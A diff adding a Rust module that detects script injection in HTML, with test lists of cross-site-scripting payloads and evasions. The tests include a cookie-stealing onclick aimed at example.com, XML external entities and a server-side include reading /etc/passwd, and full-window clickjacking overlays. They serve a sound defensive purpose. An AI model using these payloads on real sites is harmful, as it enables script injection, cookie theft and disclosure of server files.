@@ -1,0 +1,666 @@
+//! Reads a text as a browser would: tags, attributes, addresses, styles and scripts.
+use super::{
+    code::{self, Kind},
+    effort,
+};
+use memchr::{memchr, memchr_iter, memchr2_iter, memmem};
+use std::{borrow::Cow, mem};
+
+/// Names of attributes with a script in them, without the `on` before them.
+const EVENTS: &str = " abort activate afterprint afterscriptexecute afterupdate animationcancel animationend animationiteration animationstart auxclick beforeactivate beforecopy beforecut \
+     beforedeactivate beforeeditfocus beforeinput beforematch beforepaste beforeprint beforescriptexecute beforetoggle beforeunload beforeupdate begin blur bounce cancel canplay canplaythrough \
+     cellchange change click close command contextlost contextmenu contextrestored controlselect copy cuechange cut dataavailable datasetchanged datasetcomplete dblclick deactivate drag dragdrop \
+     dragend dragenter dragexit dragleave dragover dragstart drop durationchange emptied end ended error errorupdate filterchange finish focus focusin focusout formchange formdata forminput \
+     fullscreenchange fullscreenerror gotpointercapture hashchange help input invalid keydown keypress keyup languagechange layoutcomplete load loadeddata loadedmetadata loadend loadstart \
+     losecapture lostpointercapture mediacomplete mediaerror message messageerror mousedown mouseenter mouseleave mousemove mouseout mouseover mouseup mousewheel move moveend movestart offline \
+     online outofsync pagehide pagereveal pageshow pageswap paste pause play playing pointercancel pointerdown pointerenter pointerleave pointermove pointerout pointerover pointerrawupdate \
+     pointerup popstate progress propertychange ratechange readystatechange redo rejectionhandled repeat reset resize resizeend resizestart resume reverse rowdelete rowenter rowexit rowinserted \
+     rowsdelete rowsenter rowsinserted scroll scrollend scrollsnapchange scrollsnapchanging search securitypolicyviolation seek seeked seeking select selectionchange selectstart show slotchange \
+     stalled start stop storage submit suspend syncrestored timeerror timeupdate toggle touchcancel touchend touchmove touchstart trackchange transitioncancel transitionend transitionrun \
+     transitionstart undo unhandledrejection unload urlflip volumechange waiting webkitanimationend webkitanimationiteration webkitanimationstart webkitfullscreenchange webkitfullscreenerror \
+     webkitmouseforcechanged webkitmouseforcedown webkitmouseforceup webkitmouseforcewillbegin webkitplaybacktargetavailabilitychanged webkitpresentationmodechanged webkittransitionend \
+     webkitwillrevealbottom wheel zoom ";
+
+/// Whether a page with `s` in it would run something that comes from `s`.
+pub fn runs(s: &[u8]) -> bool {
+    // Letters of seven bits, which old browsers read as <script>
+    if memmem::find(s, b"\xbcscript").is_some() {
+        return true;
+    }
+    let mut left = 2;
+    let mut text = Cow::Borrowed(s);
+    // Some programs read %25%36%66 twice.
+    loop {
+        if in_page(&text) {
+            return true;
+        }
+        match without_percent(&text) {
+            Some(plain) if left > 0 => text = Cow::Owned(plain),
+            _ => return false,
+        }
+        left -= 1;
+    }
+}
+
+/// With every %41 as the sign that it stands for. Nothing: there is none.
+fn without_percent(s: &[u8]) -> Option<Vec<u8>> {
+    let digit = |at: usize| s.get(at).and_then(|c| char::from(*c).to_digit(16));
+    let is_coded = |at: usize| digit(at + 1).zip(digit(at + 2)).map(|(a, b)| (a * 16 + b) as u8);
+    memchr_iter(b'%', s).find(|at| is_coded(*at).is_some())?;
+    let mut plain = Vec::with_capacity(s.len());
+    let mut at = 0;
+    while let Some(&c) = s.get(at) {
+        let coded = if c == b'%' { is_coded(at) } else { None };
+        plain.push(coded.unwrap_or(c));
+        at += if coded.is_some() { 3 } else { 1 };
+    }
+    Some(plain)
+}
+
+fn in_page(s: &[u8]) -> bool {
+    let plain = simple(s);
+    acts(&plain, 1)
+        || code::runs(s, Kind::Page)
+        || without_marks(&plain).is_some_and(|text| acts(&text, 1))
+        || without_tags(&plain).is_some_and(|text| has_tag(&text) || handles_event(&text) || code::runs(&text, Kind::Page))
+}
+
+/// `depth`: how many texts in base64 are opened.
+fn acts(s: &[u8], depth: u8) -> bool {
+    // +ADw- stands for < in UTF-7.
+    has_tag(s) || handles_event(s) || in_address(s, depth) || in_style(s) || contains(s, "+adw") && contains(s, "utf-7")
+}
+
+/// Without the signs that browsers go over within words, and with the plain letters that programs make of some others:
+/// S&#304;CRIPT in small letters is script.
+fn simple(s: &[u8]) -> Cow<'_, [u8]> {
+    let is_control = |c: &u8| matches!(c, 0..=8 | 0xb | 0xe..=0x1f);
+    if !s.iter().any(|c| is_control(c) || matches!(c, 0xc4 | 0xc5 | 0xe2 | 0xef)) {
+        return Cow::Borrowed(s);
+    }
+    let mut plain = Vec::with_capacity(s.len());
+    let mut at = 0;
+    while let Some(&c) = s.get(at) {
+        let (letter, length) = match &s[at..] {
+            [0xc4, 0xb0 | 0xb1, ..] => (b'i', 2),
+            [0xc5, 0xbf, ..] => (b's', 2),
+            [0xe2, 0x84, 0xaa, ..] => (b'k', 3),
+            // The wide letters of Chinese and Japanese texts
+            [0xef, 0xbc, wide @ 0x81..=0xbf, ..] => (wide - 0x60, 3),
+            [0xef, 0xbd, wide @ 0x80..=0x9e, ..] => (wide - 0x20, 3),
+            _ if is_control(&c) => {
+                at += 1;
+                continue;
+            }
+            _ => (c, 1),
+        };
+        plain.push(letter);
+        at += length;
+    }
+    Cow::Owned(plain)
+}
+
+/// Without comments and the marks of plain text in XML: javas<!-- -->cript, <![CDATA[<]]>script
+fn without_marks(s: &[u8]) -> Option<Vec<u8>> {
+    memmem::find(s, b"<!")?;
+    let mut left = Vec::with_capacity(s.len());
+    let mut rest = s;
+    let mut closes = true;
+    while !rest.is_empty() {
+        if rest.starts_with(b"<!--") {
+            let end = if closes { memmem::find(rest, b"-->") } else { None };
+            closes = end.is_some();
+            rest = &rest[end.map_or(4, |n| n + 3)..];
+        } else if rest.len() >= 9 && rest[..9].eq_ignore_ascii_case(b"<![CDATA[") {
+            rest = &rest[9..];
+        } else if rest.starts_with(b"]]>") {
+            rest = &rest[3..];
+        } else {
+            left.push(rest[0]);
+            rest = &rest[1..];
+        }
+    }
+    Some(left)
+}
+
+/// What is left when a program takes the tags out: o<x>nload becomes onload, and <</b>script> becomes <script>.
+fn without_tags(s: &[u8]) -> Option<Vec<u8>> {
+    let mut left = Vec::with_capacity(s.len());
+    let mut open = None;
+    for c in s {
+        match (c, open) {
+            (b'<', _) => open = Some(left.len()),
+            (b'>', Some(start)) => {
+                // Only the inner one: what is around it is what the program lets through.
+                left.truncate(start);
+                open = None;
+                continue;
+            }
+            _ => {}
+        }
+        left.push(*c);
+    }
+    (left.len() < s.len()).then_some(left)
+}
+
+/// A tag that brings a script, another page or a style with it.
+fn has_tag(s: &[u8]) -> bool {
+    // A whole page has styles, frames and a head of its own. In a piece of one somebody has put them.
+    let start = s.trim_ascii_start();
+    let is_whole = [&b"<!doctype html"[..], b"<html", b"<head", b"<body"]
+        .iter()
+        .any(|word| start.len() > word.len() && start[..word.len()].eq_ignore_ascii_case(word));
+    let has_data = contains(s, "datasrc") || contains(s, "dataformatas");
+    // Many tags may end at the same sign. So it is known where that is, and how far the values were read for each of the two ways in which the quotes
+    // before it can belong together.
+    let (mut end, mut from, mut quotes, mut read) = (0, 0, 0, [0; 2]);
+    effort::tries(memchr_iter(b'<', s)).any(|at| {
+        let rest = &s[at + 1..];
+        if let Some(rest) = rest.strip_prefix(b"!") {
+            return is_declaration(rest);
+        }
+        // An end alone does nothing.
+        if rest.first() == Some(&b'/') && rest.get(1).is_some_and(u8::is_ascii_alphabetic) {
+            return false;
+        }
+        if at >= end {
+            end = at + memchr(b'>', &s[at..]).unwrap_or(s.len() - at);
+            (from, quotes, read) = (at, 0, [at; 2]);
+        }
+        // <x:script, < script and <?import
+        let start = at + 1 + rest.iter().take_while(|c| !c.is_ascii_alphanumeric() && !matches!(c, b'<' | b'>')).take(64).count();
+        if is_active(&s[start..], &s[start..end.max(start)], is_whole, has_data) {
+            return true;
+        }
+        quotes += memchr_iter(b'"', &s[mem::replace(&mut from, start)..start]).count();
+        let read = &mut read[quotes % 2];
+        *read = start.max(*read);
+        while *read < end {
+            let Some(open) = memchr(b'"', &s[*read..end]).map(|n| *read + n + 1) else {
+                *read = end;
+                break;
+            };
+            let close = memchr(b'"', &s[open..end]).map_or(end, |n| open + n);
+            *read = close + 1;
+            let value = &s[open..close];
+            if code::runs(value, Kind::Page) && !code::opens_page(value) {
+                return true;
+            }
+        }
+        false
+    })
+}
+
+/// Whether the tag whose name begins `rest` does something by itself. `inside`: the same up to its end.
+fn is_active(rest: &[u8], inside: &[u8], is_whole: bool, has_data: bool) -> bool {
+    let name = &rest[..rest.iter().take(64).take_while(|c| c.is_ascii_alphanumeric() || matches!(c, b':' | b'-' | b'_')).count()];
+    let name = name.rsplit(|c| *c == b':').next().unwrap_or(name);
+    let is = |names: &[&str]| names.iter().any(|n| name.eq_ignore_ascii_case(n.as_bytes()));
+    let has = |words: &[&str]| words.iter().any(|w| !effort::spend(inside.len() / 4) && contains(inside, w));
+    // <base href="/">
+    let is_own = || {
+        memmem::find(&inside.to_ascii_lowercase(), b"href=").is_some_and(|at| matches!(inside[at + 5..].trim_ascii_start(), [b'"' | b'\'', b'/', next, ..] | [b'/', next, ..] if !matches!(next, b'/' | b'\\')))
+    };
+    if is_whole
+        && (is(&["style", "link"])
+            || is(&["base"]) && is_own()
+            || is(&["iframe"]) && !has(&["srcdoc"])
+            || is(&["meta"]) && !has(&["refresh", "cookie"]))
+    {
+        return false;
+    }
+    is(&[
+        "script", "iframe", "frame", "frameset", "object", "embed", "applet", "import", "layer", "ilayer", "isindex", "bgsound", "portal",
+        "style", "marquee",
+    ]) || is(&["base", "link", "math"]) && has(&["href"])
+        || is(&["meta"]) && has(&["http-equiv", "charset"])
+        || is(&["set", "animate"]) && has(&["attributename"])
+        || is(&["xml"]) && has(&["src"])
+        || is(&["use"]) && has(&["data:"])
+        || has_data && has(&["datasrc", "dataformatas"])
+        || is_split(rest, b"script")
+}
+
+/// `s`: begins with this word, and there are signs between its letters: s/cript, scr\ipt
+fn is_split(s: &[u8], word: &[u8]) -> bool {
+    let mut left = word;
+    for c in s.iter().take(64) {
+        match left.first() {
+            None => return true,
+            Some(next) if c.eq_ignore_ascii_case(next) => left = &left[1..],
+            Some(_) if c.is_ascii_alphanumeric() || matches!(c, b'<' | b'>' | b'_') => return false,
+            Some(_) => {}
+        }
+    }
+    left.is_empty()
+}
+
+/// Whether `word`, in small letters, stands in `s`.
+fn contains(s: &[u8], word: &str) -> bool {
+    let word = word.as_bytes();
+    memchr2_iter(word[0], word[0].to_ascii_uppercase(), s)
+        .any(|at| s.len() - at >= word.len() && s[at..at + word.len()].eq_ignore_ascii_case(word))
+}
+
+/// What follows `<!`: something that brings files with it, or that a server works out.
+fn is_declaration(rest: &[u8]) -> bool {
+    let begins = |word: &[u8]| rest.len() >= word.len() && rest[..word.len()].eq_ignore_ascii_case(word);
+    // Its own names stand in [ and ], before the end of the declaration.
+    let inside = || &rest[..memchr(b'>', rest).unwrap_or(rest.len())];
+    begins(b"--#")
+        || begins(b"entity")
+        || begins(b"doctype") && !effort::spend(inside().len()) && (memchr(b'[', inside()).is_some() || contains(inside(), "system"))
+}
+
+/// Whether a link, a button or a form lies over the whole window, so that every click of a visitor goes there.
+pub fn covers(s: &[u8]) -> bool {
+    let mut at = 0;
+    while let Some(n) = memchr(b'<', &s[at..]) {
+        at += n + 1;
+        let name = &s[at..at + s[at..].iter().take(8).take_while(|c| c.is_ascii_alphabetic()).count()];
+        if ![&b"a"[..], b"form", b"button", b"input", b"area"].iter().any(|known| name.eq_ignore_ascii_case(known)) {
+            continue;
+        }
+        // To the end of the tag, which is none in the quotes of a value.
+        let (mut quote, mut last) = (0, 0);
+        let end = s[at..].iter().position(|c| {
+            match c {
+                b'"' | b'\'' if quote == 0 && last == b'=' => quote = *c,
+                c if *c == quote => quote = 0,
+                b'>' if quote == 0 => return true,
+                _ => {}
+            }
+            last = if c.is_ascii_whitespace() { last } else { *c };
+            false
+        });
+        let inside = &s[at..end.map_or(s.len(), |n| at + n)];
+        at += inside.len();
+        if !contains(inside, "fixed") {
+            continue;
+        }
+        let style: Vec<u8> = inside.iter().filter(|c| !c.is_ascii_whitespace()).map(u8::to_ascii_lowercase).collect();
+        let has = |word: &str| memmem::find(&style, word.as_bytes()).is_some();
+        let is_wide = has("width:100%") || has("width:100vw") || has("left:0") && has("right:0");
+        let is_high = has("height:100%") || has("height:100vh") || has("top:0") && has("bottom:0");
+        if has("position:fixed") && (is_wide && is_high || has("inset:0")) {
+            return true;
+        }
+    }
+    false
+}
+
+/// An attribute such as onload, in a tag or behind the end of a text in quotes.
+fn handles_event(s: &[u8]) -> bool {
+    let markup = s.iter().position(|c| matches!(c, b'<' | b'"' | b'\'' | b'`'));
+    effort::tries(memchr2_iter(b'o', b'O', s)).any(|at| {
+        if !matches!(s.get(at + 1), Some(b'n' | b'N'))
+            || at > 0 && (s[at - 1].is_ascii_alphanumeric() || matches!(s[at - 1], b'_' | b'-' | b'.' | b'$'))
+        {
+            return false;
+        }
+        let word = &s[at + 2..];
+        let word = &word[..word.iter().take(64).take_while(|c| c.is_ascii_alphabetic()).count()];
+        let rest = &s[at + 2 + word.len()..];
+        let rest = rest.trim_ascii_start();
+        // The attribute may have signs behind its name, that some browsers go over.
+        let rest =
+            &rest[rest.iter().take(16).take_while(|c| matches!(c, b'/' | b'+' | b',' | b';' | b'(' | b'\\' | b'%' | b' ')).count()..];
+        let Some(value) = rest.strip_prefix(b"=") else { return false };
+        let value = value.trim_ascii_start();
+        // The next argument of an address: onload=&render=1
+        if value.starts_with(b"&") && memchr(b';', &value[..value.len().min(12)]).is_none() && !value.starts_with(b"&#") {
+            return false;
+        }
+        let in_markup = markup.is_some_and(|m| m < at);
+        // onload="yes", or onload=1; in a list that is not a tag
+        let is_word = {
+            let value = value.strip_prefix(b"\\").unwrap_or(value);
+            let quote = value.first().copied().filter(|c| matches!(c, b'"' | b'\''));
+            let value = if quote.is_some() { &value[1..] } else { value };
+            let length = value.iter().take_while(|c| c.is_ascii_alphanumeric() || matches!(c, b'_' | b'.' | b'-' | b'+' | b'/')).count();
+            match (value.get(length), quote) {
+                (None, _) => true,
+                (Some(next), Some(quote)) => *next == quote || *next == b'\\' && value.get(length + 1) == Some(&quote),
+                // onload=alert (1) is meant to run, although a page ends the value at the blank.
+                (Some(next @ (b'>' | b' ' | b'\t' | b'\n' | b'\r' | b'"' | b'\'')), None) => {
+                    !(in_markup && *next == b' ' && value[length..].trim_ascii_start().starts_with(b"("))
+                }
+                (Some(b'&' | b',' | b';' | b'}' | b')' | b'|' | b'\\'), None) => {
+                    !in_markup && length > 0 && !effort::spend(value.len() / 8) && !contains(value, "throw")
+                }
+                _ => false,
+            }
+        };
+        let known = word.len() < 40 && {
+            let lower: Vec<u8> = [b" ", word, b" "].concat().to_ascii_lowercase();
+            memmem::find(EVENTS.as_bytes(), &lower).is_some()
+        };
+        let does = |is_one: &dyn Fn(&[u8]) -> bool| {
+            effort::spend(value.len() / 8);
+            // The attribute ends with its quote. Without one a page ends it at a blank, and somebody else goes on.
+            match value.first() {
+                Some(quote @ (b'"' | b'\'')) => is_one(&with_signs(&value[1..memchr(*quote, &value[1..]).map_or(value.len(), |n| n + 1)])),
+                _ => {
+                    is_one(&with_signs(value))
+                        || is_one(&with_signs(
+                            &value[..value.iter().position(|c| c.is_ascii_whitespace() || *c == b'>').unwrap_or(value.len())],
+                        ))
+                }
+            }
+        };
+        // A button that is a link. Without the click it would send the visitor away.
+        if word.eq_ignore_ascii_case(b"click") && does(&code::opens_page) {
+            return false;
+        }
+        // Nobody knows an event with another name, so there the code has to be whole.
+        if known {
+            !value.is_empty() && !is_word && does(&code::runs_in_event)
+        } else {
+            word.len() >= 3 && in_markup && !is_word && does(&|code| code::runs(code, Kind::Page))
+        }
+    })
+}
+
+/// With the signs in place of the names that a page has for them: parent&Tab;[&quot;open&quot;]&lpar;&rpar;
+fn with_signs(s: &[u8]) -> Cow<'_, [u8]> {
+    const SIGNS: [(&str, u8); 26] = [
+        ("tab", b' '),
+        ("newline", b' '),
+        ("nbsp", b' '),
+        ("excl", b'!'),
+        ("quot", b'"'),
+        ("num", b'#'),
+        ("dollar", b'$'),
+        ("percnt", b'%'),
+        ("amp", b'&'),
+        ("apos", b'\''),
+        ("lpar", b'('),
+        ("rpar", b')'),
+        ("ast", b'*'),
+        ("plus", b'+'),
+        ("comma", b','),
+        ("period", b'.'),
+        ("sol", b'/'),
+        ("colon", b':'),
+        ("semi", b';'),
+        ("lt", b'<'),
+        ("equals", b'='),
+        ("gt", b'>'),
+        ("lsqb", b'['),
+        ("rsqb", b']'),
+        ("lbrack", b'['),
+        ("grave", b'`'),
+    ];
+    if !s.contains(&b'&') || effort::spend(s.len()) {
+        return Cow::Borrowed(s);
+    }
+    let mut plain = Vec::with_capacity(s.len());
+    let mut rest = s;
+    while let Some(c) = rest.first() {
+        let name = if *c == b'&' { memchr(b';', &rest[..rest.len().min(10)]).map(|end| &rest[1..end]) } else { None };
+        let sign = name.and_then(|name| SIGNS.iter().find(|(word, _)| name.eq_ignore_ascii_case(word.as_bytes())));
+        plain.push(sign.map_or(*c, |(_, sign)| *sign));
+        rest = &rest[if sign.is_some() { name.map_or(1, |name| name.len() + 2) } else { 1 }..];
+    }
+    Cow::Owned(plain)
+}
+
+/// `javascript:…`, and pages in `data:`
+fn in_address(s: &[u8], depth: u8) -> bool {
+    effort::tries(memchr_iter(b':', s)).any(|at| {
+        // All of the words below end with one of these letters.
+        if !s[..at].iter().rfind(|c| !matches!(c, b'\t' | b'\n' | b'\r' | b' ')).is_some_and(|c| matches!(c, b't' | b'T' | b'a' | b'A')) {
+            return false;
+        }
+        let word = before(s, at);
+        // "javascript:void(0)" is over with the quote.
+        let rest = || {
+            let rest = &s[at + 1..];
+            let start = at - s[..at].iter().rev().take_while(|c| c.is_ascii_alphabetic()).count();
+            let quote = start.checked_sub(1).map(|n| s[n]).filter(|c| matches!(c, b'"' | b'\''));
+            let is_escaped = start > 1 && s[start - 2] == b'\\';
+            let end = quote.and_then(|quote| memchr_iter(quote, rest).find(|n| is_escaped == (*n > 0 && rest[n - 1] == b'\\')));
+            let end = end.map_or(rest.len(), |n| n - usize::from(is_escaped));
+            effort::spend(end / 4);
+            &rest[..end]
+        };
+        match &word[..] {
+            word if word.ends_with(b"script") || word == b"mocha" => {
+                // Only old browsers knew the others, so nobody has them for anything else.
+                [&b"vbscript"[..], b"livescript", b"mocha"].iter().any(|w| word.ends_with(w))
+                    || word.ends_with(b"javascript") && { code::runs_in_address(rest()) }
+            }
+            word if word.ends_with(b"data") => is_page(rest(), depth),
+            _ => false,
+        }
+    })
+}
+
+/// The letters before the sign at `at`, small and without the blanks that browsers go over.
+fn before(s: &[u8], at: usize) -> Vec<u8> {
+    let mut word: Vec<u8> = s[..at]
+        .iter()
+        .rev()
+        .filter(|c| !matches!(c, b'\t' | b'\n' | b'\r'))
+        .take_while(|c| c.is_ascii_alphabetic() || **c == b' ')
+        .filter(|c| **c != b' ')
+        .take(24)
+        .map(u8::to_ascii_lowercase)
+        .collect();
+    word.reverse();
+    // A program that takes the word out makes javascript: of javascrscriptipt:
+    if let Some(at) = memmem::find(&word, b"script")
+        && at + 6 < word.len()
+    {
+        word.drain(at..at + 6);
+    }
+    word
+}
+
+/// What stands behind `data:`
+fn is_page(rest: &[u8], depth: u8) -> bool {
+    let comma = memchr(b',', rest);
+    effort::spend(comma.unwrap_or(rest.len()) / 8);
+    let Some(comma) = comma else { return false };
+    let (kind, content) = (&rest[..comma], &rest[comma + 1..]);
+    if !["html", "xml", "script"].iter().any(|word| contains(kind, word)) {
+        return false;
+    }
+    let is_script = contains(kind, "script");
+    let does = |text: &[u8]| acts(text, depth - 1) || is_script && code::runs(text, Kind::Page);
+    if depth == 0 {
+        return true;
+    }
+    if contains(kind, "base64") {
+        let mut text = Vec::new();
+        let (mut bits, mut count) = (0u32, 0);
+        effort::spend(content.len());
+        for c in content {
+            let value = match c {
+                b'A'..=b'Z' => c - b'A',
+                b'a'..=b'z' => c - b'a' + 26,
+                b'0'..=b'9' => c - b'0' + 52,
+                b'+' | b' ' | b'-' => 62,
+                b'/' | b'_' => 63,
+                _ => break,
+            };
+            bits = bits << 6 | u32::from(value);
+            count += 6;
+            if count >= 8 {
+                count -= 8;
+                text.push((bits >> count) as u8);
+            }
+        }
+        effort::spend(text.len());
+        return does(&text);
+    }
+    does(content)
+}
+
+/// Styles that old browsers run or that bring other files with them.
+fn in_style(s: &[u8]) -> bool {
+    let read = |s: &[u8]| {
+        // What stands behind a word and this sign, for each place where they stand.
+        let behind = |word: &'static str, sign: u8, is: &dyn Fn(&[u8]) -> bool| {
+            let first = word.as_bytes()[0];
+            effort::tries(memchr2_iter(first, first.to_ascii_uppercase(), s)).any(|at| {
+                let rest = &s[at..];
+                rest.len() > word.len()
+                    && rest[..word.len()].eq_ignore_ascii_case(word.as_bytes())
+                    && rest[word.len()..].trim_ascii_start().split_first().is_some_and(|(next, rest)| *next == sign && is(rest))
+            })
+        };
+        // behavior:url(a.htc). Many pages have scroll-behavior:smooth and a picture somewhere else.
+        let fetches = |rest: &[u8]| {
+            let value = &rest[..rest.iter().position(|c| matches!(c, b';' | b'}')).unwrap_or(rest.len())];
+            !effort::spend(value.len() / 4) && contains(value, "url")
+        };
+        behind("expression", b'(', &|_| true) && s.iter().any(|c| matches!(c, b':' | b'='))
+            || behind("-moz-binding", b':', &|_| true)
+            || ["behavior", "behaviour", "binding"].into_iter().any(|word| behind(word, b':', &fetches))
+            || contains(s, "@import") && contains(s, "style")
+    };
+    if read(s) {
+        return true;
+    }
+    if memmem::find(s, b"/*").is_none() && !s.contains(&b'\\') {
+        return false;
+    }
+    let mut plain = Vec::with_capacity(s.len());
+    let mut rest = s;
+    while let Some(start) = memmem::find(rest, b"/*") {
+        plain.extend_from_slice(&rest[..start]);
+        let end = memmem::find(&rest[start + 2..], b"*/");
+        rest = end.map_or(&b""[..], |n| &rest[start + n + 4..]);
+    }
+    plain.extend_from_slice(rest);
+    plain.retain(|c| *c != b'\\');
+    read(&plain)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::runs;
+
+    #[test]
+    fn finds_what_a_browser_would_run() {
+        let missed = [
+            "<script>alert(1)</script>",
+            "<ScRipT 5-0*3 9/3=>alert(1)</ScRipT x=?",
+            "<img src=x onerror=alert(1)>",
+            "\" autofocus onfocus=alert(1) x=\"",
+            "\"autof<x>ocus o<x>nfocus=alert<x>(1)//",
+            "<D3/OnMouSEenTer=[2].find(prompt)>z",
+            "<x onnewevent=alert(1)>",
+            "<x ondragstart=&Tab;parent&Tab;['open']&Tab;&lpar;&rpar; draggable=True>",
+            "<x onclick=\"self['wind'+'ow']['one'+'rror']=alert;throw 1;\">",
+            "<body onload=;a1={x:document};;_=a1.x;_.write(1);;>",
+            "<html><head><style>a{}</style></head><body><iframe src=https://example.com/></iframe><script>go()</script></body></html>",
+            "<html><body><iframe srcdoc='<b>'></iframe></body></html>",
+            "<iframe src=https://example.com/></iframe>",
+            "<html><head><base href=//example.com/></head></html>",
+            "<!DOCTYPE a [<!ENTITY b SYSTEM \"file:///etc/hosts\">]>",
+            "<!DOCTYPE a SYSTEM \"https://example.com/a.dtd\">",
+            "<b onclick=\"location.href='https://example.com/?'+document.cookie\">",
+            "<b onclick=\"location='javascript:x()'\">",
+            "<b onload=&#97lert(1)>",
+            "<img src=x onerror=\"location.href='https://example.com/a'\">",
+            "<b onclick=\"location.href='https://example.com/a';alert(1)\">",
+            "<a href=\"javascript:alert(1)\">x</a>",
+            "java\tscript:alert(1)",
+            "javascript:location=name",
+            "<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">test</a>",
+            "<div style=\"width:expr/**/ession(alert(1))\">",
+            "<style>@import'http://example.com/a.css';</style>",
+            "<x style=\"-moz-binding:url(http://example.com/a.xml#a)\">",
+            "<x style=\"color:red;behavior:url(a.htc)\">",
+            "<x style=\"beh/**/avior : u\\rl(a.htc)\">",
+            "<!--#exec cmd=\"/bin/cat /etc/passwd\"-->",
+            "<!DOCTYPE a [<!ENTITY b SYSTEM \"file:///etc/passwd\">]>",
+            "<meta http-equiv=refresh content=0>",
+            "<base href=//example.com>",
+            "'-document.write(1)-'",
+            "\";document.vulnerable=true;//",
+            "<svg><animate onbegin=alert(1) attributeName=x dur=1s>",
+            "<svg><set attributeName=href to=javascript:alert(1)>",
+            "<iframe srcdoc=x>",
+            "*/alert(1)/*",
+            "<svg onload=;a={x:document};a.x.write(1)>",
+            "<x onclick=\"1>[confirm``]\">",
+            "<details\nopen\nontoggle\n=\na=prompt,a() x>",
+            "<</b>script</b>>confirm()<</b>/script</b>>",
+            "<IMG SRC=javascrscriptipt:prompt(1)>",
+            "<SCR\u{130}PT/SRC=data:,confirm(1)>",
+            "<img src=\"javas<!-- -->cript:alert(1)\">",
+            "<a><![CDATA[<]]>SCRIPT<![CDATA[>]]>alert(1)</a>",
+            "<input type=\"button\" action=\"confirm(1)\">",
+            "<b/%25%36%66%25%36%65mouseover=alert(1)>",
+            "<img src=\"livescript:[code]\">",
+        ]
+        .into_iter()
+        .filter(|text| !runs(text.as_bytes()));
+        assert_eq!(missed.collect::<Vec<_>>(), [""; 0]);
+    }
+
+    #[test]
+    fn finds_what_covers_a_page() {
+        for text in [
+            "<a href=//x.example style=\"position:fixed;top:0;left:0;width:100%;height:100%\">x</a>",
+            "a<b <A title='>' style='Position: Fixed; inset: 0' href=//x.example>",
+            "<form action=//x.example style='position:fixed;left:0;right:0;top:0;bottom:0'>",
+        ] {
+            assert!(super::covers(text.as_bytes()), "{text}");
+        }
+        for text in [
+            "",
+            "<",
+            "<a",
+            "<div style=\"position:fixed;inset:0\">x</div>",
+            "<a href=\"/fixed\">position:fixed;inset:0</a>",
+            "<a style=\"position:fixed;right:0;bottom:0\" href=\"#top\">Up</a>",
+            "<article style='position:fixed;inset:0'>",
+        ] {
+            assert!(!super::covers(text.as_bytes()), "{text}");
+        }
+    }
+
+    #[test]
+    fn knows_what_no_browser_would_run() {
+        let found = [
+            "",
+            "html{scroll-behavior:smooth;background:url(a.png)}div{overscroll-behavior:none}",
+            "javascript:void(0)",
+            "javascript:void(0);",
+            "javascript:;",
+            "javascript:3.2.2",
+            "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,*/*;q=0.8",
+            "data:image/svg+xml,<svg xmlns=\"http://www.w3.org/2000/svg\" role=\"img\"><path fill=\"#fff\" d=\"M1 1L13 13\"/></svg>",
+            "data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPjwvc3ZnPg==",
+            "data:font/woff;charset=utf-8;base64,d09GRgABAAAAAEpQABQAAAAAhjA",
+            "javascript:(void)",
+            "javascript: void(*);",
+            "<button onclick=\"checkValidation(this)\">",
+            "<body onload=\"document._l();\">",
+            "'`484Dw,[JL8jE),;&lw(zM b1#4>ONXMM=*U(",
+            "last line</script>",
+            "<b onclick=\"location.href='https://example.com/a?b=c';\">",
+            "https://example.com/api.js?onload=&render=1",
+            "<html><head><base href=\"/\"></head></html>",
+            "<!DOCTYPE html>\n<html><head><meta http-equiv=\"X-UA-Compatible\" content=\"IE=edge\"><style>a[b]{font-family:-apple-system}</style><link rel=icon href=/a.ico></head><body><iframe src=https://example.com/></iframe></body></html>",
+            "style=display: none;",
+            "style=jumbo&design.areas=[jumbo_front]",
+            "f963-43de;ondwanted=2;applicableoffers=1,3,5",
+            "eBstMzQkK9YP8C2T72/OnyJYw=s32-c-mo",
+            "json.event.context.window.location",
+            "<p>Hello <b>you</b></p><br>",
+            "I am online = always, on time",
+            "<BODY 0 1 2 0 3 1 1 2 2 0",
+            "a < b and c > d",
+            "<a class=\"button\" title=\"Read (more)\">on = off</a>",
+            "onload=1;onclick=2",
+        ]
+        .into_iter()
+        .filter(|text| runs(text.as_bytes()));
+        assert_eq!(found.collect::<Vec<_>>(), [""; 0]);
+    }
+}
